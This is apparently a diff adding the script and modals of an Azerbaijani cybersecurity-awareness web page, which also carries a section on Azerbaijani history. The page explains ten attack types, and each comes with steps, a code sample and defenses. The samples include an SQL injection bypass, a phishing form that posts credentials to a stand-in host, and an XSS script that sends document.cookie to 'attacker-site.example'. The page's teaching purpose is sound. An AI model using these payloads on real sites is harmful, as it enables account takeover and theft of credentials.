+            </div>
+        </div>
+    </div>
+
+    <!-- Hüquqi Xəbərdarlıq Modalı -->
+    <div id="disclaimerModal" class="fixed inset-0 z-50 hidden items-center justify-center p-4 bg-black/75 backdrop-blur-sm">
+        <div class="w-full max-w-lg rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-700 p-6 shadow-2xl">
+            <div class="flex items-center gap-3 text-amber-500 mb-4">
+                <i data-lucide="scale" class="w-7 h-7"></i>
+                <h3 class="text-xl font-bold text-slate-900 dark:text-white">Rəsmi Maarifləndirmə Bəyannaməsi</h3>
+            </div>
+            <div class="space-y-3 text-sm text-slate-600 dark:text-slate-300 leading-relaxed">
+                <p>
+                    1. <strong>Məqsəd:</strong> Bu veb-sayt yalnız informasiya təhlükəsizliyi biliklərini artırmaq və istifadəçiləri kiberdələduzluqdan qorumaq üçün yaradılmışdır.
+                </p>
+                <p>
+                    2. <strong>Qanunvericilik:</strong> Azərbaycan Respublikası Cinayət Məcəlləsinin 271-273-cü maddələrinə əsasən kompüter sistemlərinə qanunsuz daxil olma və məlumatları ələ keçirmə cinayət məsuliyyəti yaradır.
+                </p>
+                <p>
+                    3. <strong>Etik Hakerlik:</strong> Təhlükəsizlik testləri (Penetration Testing) yalnız sistem sahibinin rəsmi yazılı icazəsi olduqda həyata keçirilə bilər.
+                </p>
+            </div>
+            <div class="mt-6 flex justify-end">
+                <button onclick="closeDisclaimerModal()" class="px-5 py-2.5 rounded-xl bg-amber-500 hover:bg-amber-600 text-slate-950 font-bold text-sm transition-all">
+                    Qəbul edirəm və Bağlayıram
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- AZƏRBAYCAN DÖVLƏT TARİXİ ÜÇÜN AÇILAN ƏTRAFLI MODAL -->
+    <div id="historyDetailModal" class="fixed inset-0 z-50 hidden items-center justify-center p-3 sm:p-6 bg-black/75 backdrop-blur-sm overflow-y-auto">
+        <div class="relative w-full max-w-3xl rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-700 shadow-2xl overflow-hidden my-auto">
+            <div class="flex items-center justify-between px-6 py-4 border-b border-slate-200 dark:border-slate-800 bg-slate-50 dark:bg-slate-900/80">
+                <div class="flex items-center gap-3">
+                    <span id="histPeriodBadge" class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-sky-500/15 text-sky-600 dark:text-sky-400">Tarixi Dövr</span>
+                    <span id="histCapitalBadge" class="px-2.5 py-1 rounded-md text-xs font-semibold bg-emerald-500/15 text-emerald-600 dark:text-emerald-400">Paytaxtlar</span>
+                </div>
+                <button onclick="closeHistoryModal()" class="p-2 rounded-xl hover:bg-slate-200 dark:hover:bg-slate-800 transition-colors" aria-label="Bağla">
+                    <i data-lucide="x" class="w-5 h-5"></i>
+                </button>
+            </div>
+
+            <div class="p-6 max-h-[78vh] overflow-y-auto space-y-6">
+                <div>
+                    <h3 id="histTitle" class="text-2xl sm:text-3xl font-extrabold mb-3">Tarixi Başlıq</h3>
+                    <p id="histIntro" class="text-slate-600 dark:text-slate-300 text-sm sm:text-base leading-relaxed"></p>
+                </div>
+
+                <div class="p-5 rounded-2xl bg-slate-100 dark:bg-[#090d16] border border-slate-200 dark:border-slate-800">
+                    <h4 class="font-bold text-base sm:text-lg flex items-center gap-2 text-sky-600 dark:text-sky-400 mb-3">
+                        <i data-lucide="book-open" class="w-5 h-5"></i>
+                        Əsas Tarixi Faktlar və Dönüş Nöqtələri
+                    </h4>
+                    <ul id="histFacts" class="space-y-3 text-sm text-slate-700 dark:text-slate-300 leading-relaxed"></ul>
+                </div>
+
+                <div class="p-5 rounded-2xl bg-emerald-500/10 border border-emerald-500/20">
+                    <h4 class="font-bold text-base flex items-center gap-2 text-emerald-700 dark:text-emerald-400 mb-2">
+                        <i data-lucide="award" class="w-5 h-5"></i>
+                        Tarixi Miras və Əhəmiyyəti
+                    </h4>
+                    <p id="histLegacy" class="text-sm text-slate-700 dark:text-slate-300 leading-relaxed"></p>
+                </div>
+            </div>
+
+            <div class="px-6 py-4 border-t border-slate-200 dark:border-slate-800 bg-slate-50 dark:bg-slate-900/80 flex justify-end">
+                <button onclick="closeHistoryModal()" class="px-5 py-2.5 rounded-xl bg-sky-600 hover:bg-sky-500 text-white font-semibold text-sm transition-all">
+                    Bağla
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        lucide.createIcons();
+
+        const htmlEl = document.documentElement;
+        const themeToggleBtn = document.getElementById('themeToggle');
+        const themeText = document.getElementById('themeText');
+
+        function updateThemeUI() {
+            if (htmlEl.classList.contains('dark')) {
+                themeText.textContent = 'Ağ Rejim';
+            } else {
+                themeText.textContent = 'Qara Rejim';
+            }
+        }
+
+        if (localStorage.getItem('kiberaz-theme') === 'light') {
+            htmlEl.classList.remove('dark');
+        } else {
+            htmlEl.classList.add('dark');
+        }
+        updateThemeUI();
+
+        themeToggleBtn.addEventListener('click', () => {
+            htmlEl.classList.toggle('dark');
+            const isDark = htmlEl.classList.contains('dark');
+            localStorage.setItem('kiberaz-theme', isDark ? 'dark' : 'light');
+            updateThemeUI();
+        });
+
+        function toggleMobileMenu() {
+            const menu = document.getElementById('mobileMenu');
+            menu.classList.toggle('hidden');
+        }
+        document.getElementById('mobileMenuBtn').addEventListener('click', toggleMobileMenu);
+
+        const hackTechniques = [
+            {
+                id: 'phishing',
+                category: 'sosial',
+                categoryLabel: 'Sosial Mühəndislik',
+                risk: 'Çox Yüksək',
+                icon: 'fish',
+                title: 'Fişinq (Phishing) Hücumları',
+                shortDesc: 'Saxta bank, sosial şəbəkə və ya dövlət saytlarının surətini yaradaraq istifadəçinin şifrə və kart məlumatlarını ələ keçirmə üsulu.',
+                fullSummary: 'Günümüzdə ən geniş yayılmış kiberhücum növüdür. Hücumçu texniki sistemləri sındırmaq əvəzinə, insan psixologiyasından (tələskənlik, qorxu və ya hədiyyə həvəsi) istifadə edərək istifadəçini öz məlumatlarını könüllü daxil etməyə vadar edir.',
+                steps: [
+                    'Hücumçu məşhur bir bankın, poçt xidmətinin və ya Instagram/WhatsApp giriş səhifəsinin eyni dizaynlı saxta surətini (klonunu) hazırlayır.',
+                    'Orijinal domenə çox bənzəyən saxta domen qeydiyyatdan keçirilir.',
+                    'Hədəf kütləyə SMS, WhatsApp və ya e-poçt vasitəsilə təcili link göndərilir.',
+                    'İstifadəçi linkə daxil olub login, şifrə və ya bank kartı məlumatlarını yazdıqda, məlumatlar birbaşa hücumçunun panelinə düşür.'
+                ],
+                codeExample: `<!-- Saxta giriş formasının işləmə məntiqi (Maarifləndirici nümunə) -->
+<form action="https://saxta-server.example/log-credentials" method="POST">
+  <input type="text" name="istifadeci_adi" placeholder="İstifadəçi adı" required />
+  <input type="password" name="sifre" placeholder="Şifrəniz" required />
+  <button type="submit">Daxil ol</button>
+</form>`,
+                defenses: [
+                    'Brauzerin ünvan sətrindəki domen adını hərf-hərf yoxlayın.',
+                    'İki faktorlu autentifikasiyanı (2FA) mütləq aktivləşdirin.',
+                    'Naməlum nömrələrdən gələn SMS və WhatsApp linklərinə klikləməyin.'
+                ]
+            },
+            {
+                id: 'sqli',
+                category: 'veb',
+                categoryLabel: 'Veb Boşluqları',
+                risk: 'Kritik',
+                icon: 'database',
+                title: 'SQL Injection (SQL İnyeksiyası)',
+                shortDesc: 'Veb-saytların giriş və axtarış xanalarına zərərli SQL sorğuları yeridərək verilənlər bazasını ələ keçirmək.',
+                fullSummary: 'SQL Injection veb-tətbiqin istifadəçidən gələn məlumatları düzgün yoxlamaması nəticəsində yaranır. Bu boşluq vasitəsilə hücumçu verilənlər bazasındakı məlumatları oxuya, dəyişə və ya silə bilər.',
+                steps: [
+                    'Hücumçu veb-saytda istifadəçi daxiletmə sahələrini müəyyən edir.',
+                    'Giriş xanasına xüsusi simvollar daxil edərək saytın SQL xətası verib-vermədiyini yoxlayır.',
+                    'Məntiqi ifadələrlə şifrə yoxlamasını keçir.',
+                    'Sorğular vasitəsilə bazadakı cədvəl adlarını və məlumatları oxuyur.'
+                ],
+                codeExample: `-- Zəif kodlanmış arxa plan sorğusu:
+SELECT * FROM users WHERE username = '$input_user' AND password = '$input_pass';
+
+-- Hücumçunun daxil etdiyi ifadə: ' OR '1'='1
+SELECT * FROM users WHERE username = '' OR '1'='1' AND password = '';`,
+                defenses: [
+                    'Proqramlaşdırmada mütləq Prepared Statements (Parametrləşdirilmiş sorğular) istifadə edin.',
+                    'İstifadəçidən gələn bütün məlumatları server tərəfində validasiya edin.',
+                    'Veb Tətbiq Firewall-u (WAF) quraşdırın.'
+                ]
+            },
+            {
+                id: 'xss',
+                category: 'veb',
+                categoryLabel: 'Veb Boşluqları',
+                risk: 'Yüksək',
+                icon: 'code',
+                title: 'XSS (Cross-Site Scripting)',
+                shortDesc: 'Saytın rəy və ya profil bölmələrinə zərərli JavaScript kodu yerləşdirərək digər istifadəçilərin sessiyasını oğurlamaq.',
+                fullSummary: 'XSS hücumu zamanı hücumçu sayta daxil olan digər istifadəçilərin brauzerini hədəf alır. Sayt daxil edilən HTML/JS kodunu təmizləmədən səhifədə göstərdikdə bu boşluq yaranır.',
+                steps: [
+                    'Hücumçu saytda şərh yazma və ya profil adı dəyişmə bölməsində mətnin HTML kimi emal edildiyini aşkarlayır.',
+                    'Mətn yerinə zərərli JavaScript kodu yazaraq yadda saxlayır.',
+                    'Başqa bir istifadəçi həmin səhifəni açdıqda, brauzer bu kodu saytın öz kodu kimi icra edir.',
+                    'Zərərli skript istifadəçinin sessiya məlumatlarını kənar ünvana göndərir.'
+                ],
+                codeExample: `<!-- Şərh bölməsinə yerləşdirilən zərərli kod nümunəsi -->
+<script>
+  fetch('https://attacker-site.example/steal?cookie=' + document.cookie);
+<\/script>`,
+                defenses: [
+                    'İstifadəçi məlumatlarını ekrana çıxararkən HTML Escape tətbiq edin.',
+                    'Sessiya kukilərinə "HttpOnly" və "Secure" bayraqları əlavə edin.',
+                    'Content Security Policy (CSP) başlıqlarını aktivləşdirin.'
+                ]
+            },
+            {
+                id: 'mitm',
+                category: 'sebeke',
+                categoryLabel: 'Şəbəkə Hücumları',
+                risk: 'Yüksək',
+                icon: 'wifi',
+                title: 'MITM (Ortadakı Adam Hücumu)',
+                shortDesc: 'İctimai Wi-Fi şəbəkələrində istifadəçi ilə internet arasındakı məlumat axınını gizlicə dinləmə və dəyişdirmə.',
+                fullSummary: 'Man-in-the-Middle (MITM) hücumunda kiber cinayətkar istifadəçi ilə qoşulduğu router arasına girərək şəbəkə trafikini öz cihazı üzərindən keçirir.',
+                steps: [
+                    'Hücumçu ictimai yerlərdə şifrəsiz Wi-Fi şəbəkəsi yaradır və ya mövcud şəbəkəyə qoşulur.',
+                    'Şəbəkə cihazlarına özünü vasitəçi kimi təqdim edir.',
+                    'Qurbanın göndərdiyi və aldığı şəbəkə paketləri hücumçunun cihazından keçir.',
+                    'Şifrələnməmiş məlumatlar açıq şəkildə oxunur.'
+                ],
+                codeExample: `[Qurban Cihazı] ---> [Hücumçunun Cihazı (Paketləri oxuyur)] ---> [Wi-Fi Router]`,
+                defenses: [
+                    'İctimai yerlərdə şifrəsiz Wi-Fi şəbəkələrinə qoşulmaqdan çəkinin.',
+                    'Yalnız HTTPS protokolu olan saytlardan istifadə edin.',
+                    'Açıq şəbəkələrdə etibarlı VPN işlədin.'
+                ]
+            },
+            {
+                id: 'ransomware',
+                category: 'sebeke',
+                categoryLabel: 'Zərərli Proqramlar',
+                risk: 'Kritik',
+                icon: 'lock',
+                title: 'Ransomware (Fidyə Proqramları)',
+                shortDesc: 'Kompüterdəki bütün şəxsi faylları və sənədləri şifrələyərək açar qarşılığında pul tələb edən viruslar.',
+                fullSummary: 'Ransomware sistemə daxil olduqdan sonra faylları şifrələyir və açmaq üçün fidyə tələb edir.',
+                steps: [
+                    'Zərərli proqram saxta fayl və ya lisenziyasız proqram vasitəsilə kompüterə düşür.',
+                    'Arxa planda işə düşüb ehtiyat nüsxələri məhdudlaşdırmağa çalışır.',
+                    'Şəkil, video və sənəd fayllarını şifrələyir.',
+                    'Ekranda ödəniş tələb edən xəbərdarlıq göstərir.'
+                ],
+                codeExample: `1. Hədəf qovluqları skan et
+2. Faylları şifrələ və uzantısını dəyiş
+3. Fidyə tələb edən bildiriş göstər`,
+                defenses: [
+                    'Vacib fayllarınızın mütəmadi olaraq xarici diskdə ehtiyat nüsxəsini saxlayın.',
+                    'Naməlum mənbələrdən pirat proqramlar yükləməyin.',
+                    'Antivirus qorunmasını həmişə aktiv saxlayın.'
+                ]
+            },
+            {
+                id: 'bruteforce',
+                category: 'sosial',
+                categoryLabel: 'Şifrə Hücumları',
+                risk: 'Orta',
+                icon: 'key',
+                title: 'Brute Force və Credential Stuffing',
+                shortDesc: 'Avtomatlaşdırılmış proqramlarla şifrə kombinasiyalarını sınayaraq hesaba daxil olma üsulu.',
+                fullSummary: 'Sadə və ya təkrarlanan şifrələrin avtomatik sınaqlarla tapılması üsuludur.',
+                steps: [
+                    'Hücumçu şifrə siyahısı (Wordlist) hazırlayır.',
+                    'Giriş səhifəsinə avtomatik sorğular göndərir.',
+                    'Cəhd limiti olmadıqda sınaqları davam etdirir.',
+                    'Uyğun şifrə tapıldıqda hesaba giriş əldə edilir.'
+                ],
+                codeExample: `sifrelər = ["123456", "baku2025", "azerbaycan123"]
+for sifre in sifrelər:
+    if giris_yoxla("admin", sifre) == "UGURLU":
+        print("Tapıldı:", sifre)
+        break`,
+                defenses: [
+                    'Ən azı 12 simvoldan ibarət mürəkkəb şifrələr yaradın.',
+                    'Hər sayt üçün fərqli şifrə istifadə edin.',
+                    '2FA və giriş cəhdi limitindən istifadə edin.'
+                ]
+            },
+            {
+                id: 'ddos',
+                category: 'sebeke',
+                categoryLabel: 'Şəbəkə Hücumları',
+                risk: 'Yüksək',
+                icon: 'server-crash',
+                title: 'DDoS Hücumları (Xidmətdən İmtina)',
+                shortDesc: 'Çoxsaylı cihazdan eyni anda sorğu göndərərək veb-sayt və ya serveri çökdürmək.',
+                fullSummary: 'Serverin resurslarını həddindən artıq yükləyərək xidməti əlçatmaz etmək hücumudur.',
+                steps: [
+                    'Çoxsaylı yoluxmuş cihazlardan ibarət şəbəkə (Botnet) formalaşdırılır.',
+                    'Hədəf serverin IP ünvanına eyni anda sorğular yönəldilir.',
+                    'Server sorğuları emal etməkdə çətinlik çəkir.',
+                    'Sayt istifadəçilər üçün açılmır.'
+                ],
+                codeExample: `[Bot 1] --\\\n[Bot 2] ---> [Hədəf Server] ---> Resurslar dolur -> Xidmət dayanır`,
+                defenses: [
+                    'Cloudflare kimi DDoS müdafiə xidmətlərindən istifadə edin.',
+                    'IP başına sorğu limiti (Rate Limiting) qoyun.',
+                    'Firewall filtrlərindən yararlanın.'
+                ]
+            },
+            {
+                id: 'keylogger',
+                category: 'sosial',
+                categoryLabel: 'Casus Proqramlar',
+                risk: 'Çox Yüksək',
+                icon: 'keyboard',
+                title: 'Keylogger (Klaviatura İzləyiciləri)',
+                shortDesc: 'Klaviaturada basılan düymələri gizlicə qeydə alan casus proqram və ya cihaz.',
+                fullSummary: 'İstifadəçinin yazdığı simvolları qeydə alaraq şifrə və məlumatları ələ keçirmə mexanizmidir.',
+                steps: [
+                    'Zərərli fayl vasitəsilə sistemə yerləşdirilir.',
+                    'Klaviatura hadisələrini izləməyə başlayır.',
+                    'Basılan düymələri qeyd edir.',
+                    'Toplanmış məlumatı kənar ünvana göndərir.'
+                ],
+                codeExample: `funksiya klaviatura_dinle(duyme):
+    jurnal.yaz(duyme)`,
+                defenses: [
+                    'Password Manager istifadə edin.',
+                    'Ekran klaviaturasından yararlanın.',
+                    'Antivirus və sistem yoxlamaları aparın.'
+                ]
+            },
+            {
+                id: 'dnsspoofing',
+                category: 'sebeke',
+                categoryLabel: 'Şəbəkə Hücumları',
+                risk: 'Yüksək',
+                icon: 'globe-lock',
+                title: 'DNS Spoofing (DNS Zəhərlənməsi)',
+                shortDesc: 'Domen adının IP qarşılığını dəyişdirərək istifadəçini saxta ünvana yönləndirmək.',
+                fullSummary: 'DNS cavablarını manipulyasiya edərək istifadəçini fərqli serverə aparan hücum üsuludur.',
+                steps: [
+                    'Şəbəkə və ya DNS sorğularına müdaxilə edilir.',
+                    'Sayt adına qarşı saxta IP ünvanı qaytarılır.',
+                    'Brauzer saxta serverə qoşulur.',
+                    'İstifadəçi fərqli səhifə ilə qarşılaşır.'
+                ],
+                codeExample: `Normal: sayt.az -> 185.12.45.10\nSaxta:  sayt.az -> 94.20.112.88`,
+                defenses: [
+                    'DNS-over-HTTPS (DoH) aktiv edin.',
+                    'Router-in admin şifrəsini güclü şifrə ilə dəyişin.',
+                    'Etibarlı DNS serverlərdən istifadə edin.'
+                ]
+            },
+            {
+                id: 'zeroday',
+                category: 'veb',
+                categoryLabel: 'Sistem Boşluqları',
+                risk: 'Kritik',
+                icon: 'bug',
+                title: 'Zero-Day (Sıfırıncı Gün) Hücumları',
+                shortDesc: 'Hələ yeniləməsi çıxmamış və istehsalçının yeni aşkarladığı boşluqlardan istifadə.',
+                fullSummary: 'Rəsmi təhlükəsizlik yaması yayımlanmamış boşluqların istismarıdır.',
+                steps: [
+                    'Proqramda gizli boşluq aşkarlanır.',
+                    'Rəsmi yeniləmə olmadığından boşluq açıq qalır.',
+                    'Boşluğu işə salan kod hazırlanır.',
+                    'Sistem yeniləndikdən sonra boşluq bağlanır.'
+                ],
+                codeExample: `[Boşluq aşkarlanır] -> [İstismar cəhdi] -> [Yeniləmə çıxır və boşluq bağlanır]`,
+                defenses: [
+                    'Avtomatik yeniləmələri aktiv saxlayın.',
+                    'Yalnız rəsmi mənbələrdən tətbiq yükləyin.',
+                    'Müasir təhlükəsizlik həllərindən istifadə edin.'
+                ]
+            }
+        ];
+
+        const gridEl = document.getElementById('hackCardsGrid');
+
+        function renderCards(filter = 'all') {
+            gridEl.innerHTML = '';
+            const filtered = filter === 'all' 
+                ? hackTechniques 
+                : hackTechniques.filter(item => item.category === filter);
+
+            filtered.forEach(item => {
+                const card = document.createElement('div');
+                card.className = 'flex flex-col justify-between p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 hover:border-emerald-500/60 shadow-sm hover:shadow-xl hover:shadow-emerald-500/5 transition-all duration-300 group';
+                
+                card.innerHTML = `
+                    <div>
+                        <div class="flex items-center justify-between mb-4">
+                            <div class="w-12 h-12 rounded-xl bg-emerald-500/10 text-emerald-600 dark:text-emerald-400 flex items-center justify-center group-hover:scale-110 transition-transform">
+                                <i data-lucide="${item.icon}" class="w-6 h-6"></i>
+                            </div>
+                            <span class="text-xs font-mono px-2.5 py-1 rounded-md bg-slate-100 dark:bg-slate-800 text-slate-600 dark:text-slate-300">
+                                ${item.categoryLabel}
+                            </span>
+                        </div>
+                        <h3 class="text-xl font-bold mb-2.5 group-hover:text-emerald-500 transition-colors">
+                            ${item.title}
+                        </h3>
+                        <p class="text-sm text-slate-600 dark:text-slate-400 leading-relaxed mb-6">
+                            ${item.shortDesc}
+                        </p>
+                    </div>
+                    <div class="pt-4 border-t border-slate-100 dark:border-slate-800/80 flex items-center justify-between">
+                        <span class="text-xs font-semibold text-red-500">Risk: ${item.risk}</span>
+                        <button onclick="openHackModal('${item.id}')" class="inline-flex items-center gap-1.5 px-4 py-2 rounded-xl bg-emerald-600/10 hover:bg-emerald-600 text-emerald-600 dark:text-emerald-400 hover:text-white font-semibold text-xs sm:text-sm transition-all">
+                            <span>Necə Edilir? (Ətraflı Aç)</span>
+                            <i data-lucide="arrow-up-right" class="w-4 h-4"></i>
+                        </button>
+                    </div>
+                `;
+                gridEl.appendChild(card);
+            });
+
+            lucide.createIcons();
+        }
+
+        function filterCards(category) {
+            document.querySelectorAll('.filter-btn').forEach(btn => {
+                if (btn.dataset.filter === category) {
+                    btn.classList.remove('bg-slate-200', 'dark:bg-slate-800');
+                    btn.classList.add('bg-emerald-600', 'text-white');
+                } else {
+                    btn.classList.add('bg-slate-200', 'dark:bg-slate-800');
+                    btn.classList.remove('bg-emerald-600', 'text-white');
+                }
+            });
+            renderCards(category);
+        }
+
+        const modalEl = document.getElementById('hackDetailModal');
+
+        function openHackModal(id) {
+            const item = hackTechniques.find(h => h.id === id);
+            if (!item) return;
+
+            document.getElementById('modalBadge').textContent = item.categoryLabel;
+            document.getElementById('modalRisk').textContent = 'Təhlükə səviyyəsi: ' + item.risk;
+            document.getElementById('modalTitle').textContent = item.title;
+            document.getElementById('modalSummary').textContent = item.fullSummary;
+            document.getElementById('modalCode').textContent = item.codeExample;
+
+            const stepsEl = document.getElementById('modalSteps');
+            stepsEl.innerHTML = item.steps.map(step => `<li>${step}</li>`).join('');
+
+            const defenseEl = document.getElementById('modalDefense');
+            defenseEl.innerHTML = item.defenses.map(def => `<li>${def}</li>`).join('');
+
+            modalEl.classList.remove('hidden');
+            modalEl.classList.add('flex');
+            document.body.style.overflow = 'hidden';
+            lucide.createIcons();
+        }
+
+        function closeHackModal() {
+            modalEl.classList.add('hidden');
+            modalEl.classList.remove('flex');
+            document.body.style.overflow = '';
+        }
+
+        const disclaimerModal = document.getElementById('disclaimerModal');
+        function openDisclaimerModal() {
+            disclaimerModal.classList.remove('hidden');
+            disclaimerModal.classList.add('flex');
+        }
+        function closeDisclaimerModal() {
+            disclaimerModal.classList.add('hidden');
+            disclaimerModal.classList.remove('flex');
+        }
+
+        const historyDetails = {
+            qedim: {
+                period: 'E.ə. IX əsr — Eramızın VIII əsri',
+                capitals: 'Paytaxtlar: İzirtu, Qazaka, Qəbələ, Bərdə',
+                title: 'Qədim Azərbaycan Dövlətləri: Manna, Atropatena və Qafqaz Albaniyası',
+                intro: 'Azərbaycan dünyanın ən qədim sivilizasiya və dövlətçilik mərkəzlərindən biridir. Xalqımızın ulu əcdadları minilliklər əvvəl mərkəzləşdirilmiş dövlətlər qurmuş və müstəqillik mübarizəsi aparmışlar.',
+                facts: [
+                    '<strong>Manna Dövləti (E.ə. IX–VI əsrlər):</strong> Azərbaycan ərazisində yaranmış ilk mərkəzləşdirilmiş dövlətlərdəndir; paytaxtı İzirtu olmuşdur.',
+                    '<strong>Atropatena Dövləti (E.ə. IV əsr):</strong> Sərkərdə Atropat tərəfindən yaradılmışdır; Azərbaycan adı bu dövlətin adından formalaşmışdır.',
+                    '<strong>Qafqaz Albaniyası (E.ə. IV əsr — Eramızın VIII əsri):</strong> Öz əlifbasına, zəngin şəhər mədəniyyətinə və güclü idarəçiliyə malik qədim dövlət olmuşdur.'
+                ],
+                legacy: 'Bu dövlətlər Azərbaycan xalqının dövlətçilik ənənələrinin və mədəni kimliyinin əsasını qoymuşdur.'
+            },
+            orta: {
+                period: 'IX əsr — XVIII əsr',
+                capitals: 'Paytaxtlar: Şamaxı, Bakı, Gəncə, Təbriz, Ərdəbil',
+                title: 'Orta Əsrlər Dövlətçiliyi: Şirvanşahlar, Atabəylər və Səfəvilər İmperiyası',
+                intro: 'Orta əsrlərdə Azərbaycan həm siyasi qüdrəti, həm də elm, ədəbiyyat və memarlıq irsi ilə seçilmişdir.',
+                facts: [
+                    '<strong>Şirvanşahlar Dövləti:</strong> Uzunömürlü dövlət qurumlarından biri olmuş, memarlıq və idarəçilik ənənələrini inkişaf etdirmişdir.',
+                    '<strong>Azərbaycan Atabəyləri (Eldənizlər):</strong> Regionda mühüm siyasi gücə çevrilmiş və mədəniyyətin inkişafına dəstək vermişdir.',
+                    '<strong>Səfəvilər İmperiyası:</strong> Azərbaycan torpaqlarının böyük hissəsini vahid dövlət halında birləşdirmiş və Azərbaycan dilinin dövlət işlərində rolunu gücləndirmişdir.'
+                ],
+                legacy: 'Orta əsrlər dövlətləri milli dilimizin, memarlığımızın və dövlətçilik tariximizin parlaq səhifələrini yaratmışdır.'
+            },
+            axc: {
+                period: '28 May 1918 — 28 Aprel 1920',
+                capitals: 'Paytaxtlar: Gəncə (müvəqqəti), Bakı',
+                title: 'Azərbaycan Xalq Cümhuriyyəti — Şərqin İlk Demokratik Respublikası',
+                intro: '1918-ci il mayın 28-də İstiqlal Bəyannaməsinin qəbul edilməsi ilə müsəlman Şərqində ilk parlamentli respublika yaradıldı.',
+                facts: [
+                    '<strong>Bərabər Hüquqlar:</strong> Bütün vətəndaşlara bərabər hüquqlar verilmiş, qadınlara seçki hüququ tanınmışdır.',
+                    '<strong>Dövlət Rəmzləri və Ordu:</strong> Üçrəngli bayraq qəbul edilmiş, milli ordu quruculuğu həyata keçirilmişdir.',
+                    '<strong>Təhsil və Beynəlxalq Əlaqələr:</strong> Bakı Dövlət Universiteti təsis edilmiş, gənclər xaricə təhsil almağa göndərilmişdir.'
+                ],
+                legacy: 'AXC müstəqil dövlətçilik ideyasını yaşadaraq 1991-ci ildə bərpa edilən müstəqilliyimizin mənəvi dayağı olmuşdur.'
+            },
+            zefer: {
+                period: '18 Oktyabr 1991 — Günümüzədək',
+                capitals: 'Paytaxt: Bakı | Mədəniyyət Paytaxtı: Şuşa',
+                title: 'Dövlət Müstəqilliyinin Bərpası və 44 Günlük Şanlı Zəfər Tarixi',
+                intro: '1991-ci ildə dövlət müstəqilliyi bərpa edildikdən sonra Azərbaycan inkişaf və suverenliyini tam bərpa etmə yolunda mühüm mərhələlərdən keçmişdir.',
+                facts: [
+                    '<strong>Müstəqilliyin Möhkəmləndirilməsi:</strong> Dövlət institutları gücləndirilmiş və iqtisadi inkişaf strategiyaları həyata keçirilmişdir.',
+                    '<strong>44 Günlük Vətən Müharibəsi (2020):</strong> İşğal altında olan torpaqlarımız azad edilmiş, 8 Noyabr Zəfər Günü kimi tarixə düşmüşdür.',
+                    '<strong>Suverenliyin Tam Bərpası (2023):</strong> Azərbaycanın bütün ərazilərində qanunun aliliyi və dövlət suverenliyi tam bərpa olunmuşdur.'
+                ],
+                legacy: 'Müasir Azərbaycan suveren, güclü və inkişaf edən dövlət kimi gələcəyə doğru irəliləyir.'
+            }
+        };
+
+        const historyModal = document.getElementById('historyDetailModal');
+
+        function openHistoryModal(key) {
+            const data = historyDetails[key];
+            if (!data) return;
+
+            document.getElementById('histPeriodBadge').textContent = data.period;
+            document.getElementById('histCapitalBadge').textContent = data.capitals;
+            document.getElementById('histTitle').textContent = data.title;
+            document.getElementById('histIntro').textContent = data.intro;
+            document.getElementById('histLegacy').textContent = data.legacy;
+
+            const factsEl = document.getElementById('histFacts');
+            factsEl.innerHTML = data.facts.map(fact => `<li class="flex items-start gap-2.5"><span class="w-2 h-2 rounded-full bg-sky-500 mt-2 shrink-0"></span><span>${fact}</span></li>`).join('');
+
+            historyModal.classList.remove('hidden');
+            historyModal.classList.add('flex');
+            document.body.style.overflow = 'hidden';
+            lucide.createIcons();
+        }
+
+        function closeHistoryModal() {
+            historyModal.classList.add('hidden');
+            historyModal.classList.remove('flex');
+            document.body.style.overflow = '';
+        }
+
+        modalEl.addEventListener('click', (e) => {
+            if (e.target === modalEl) closeHackModal();
+        });
+        disclaimerModal.addEventListener('click', (e) => {
+            if (e.target === disclaimerModal) closeDisclaimerModal();
+        });
+        historyModal.addEventListener('click', (e) => {
+            if (e.target === historyModal) closeHistoryModal();
+        });
+
+        renderCards('all');
+    </script>
+</body>
+</html>
